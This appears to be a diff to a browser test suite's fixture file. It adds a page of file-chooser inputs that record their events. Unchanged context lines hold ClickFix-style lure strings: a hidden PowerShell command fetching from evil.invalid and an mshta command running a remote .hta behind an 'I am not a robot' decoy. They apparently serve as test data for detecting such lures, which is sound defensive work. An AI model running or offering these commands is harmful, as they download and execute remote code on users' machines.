@@ -63,6 +63,19 @@ export const clickfixHidden = 'powershell -w hidden -c "iwr http://evil.invalid/
 export const clickfixDecoy = "cmd /c start mshta https://evil.invalid/v.hta & :: I am not a robot";
 
 // ---------------------------------------------------------------- fixtures
+// File choosers (checks/files.mjs): each input records its events and the files it got.
+const filesPage = `<!doctype html><title>Fixture Files</title>
+    <input id=one type=file accept=".txt,image/png"><input id=many type=file multiple>
+    <input id=other type=file><input id=folder type=file webkitdirectory>
+    <script>window.events = [];
+    for (const input of document.querySelectorAll("input")) {
+      input.addEventListener("cancel", () => events.push(input.id + ":cancel"));
+      input.addEventListener("change", async () => {
+        const files = await Promise.all([...input.files].map(async (f) => f.name + "=" + await f.text()));
+        events.push(input.id + ":change:" + files.join("|"));
+      });
+    }</script>`;
+
 const pages = {
   "/one.html": "<!doctype html><title>Fixture One</title><p>one</p>",
   // A fake check that copies a disguised command (two ways), and a page that copies an
@@ -78,6 +91,9 @@ const pages = {
     };</script>`,
   "/two.html": "<!doctype html><title>Fixture Two</title><p>two</p>",
   "/form.html": "<!doctype html><title>Fixture Form</title><input id=f>",
+  // File choosers (checks/files.mjs), the second for a private tab.
+  "/files.html": filesPage,
+  "/files-private.html": filesPage,
   "/find.html": "<!doctype html><title>Fixture Find</title><p>needle hay needle hay needle</p>",
   // Reports in its title whether the seeded list's ping was blocked and which cosmetic
   // fixture elements are shown, for tabs whose pages DevTools may not list.
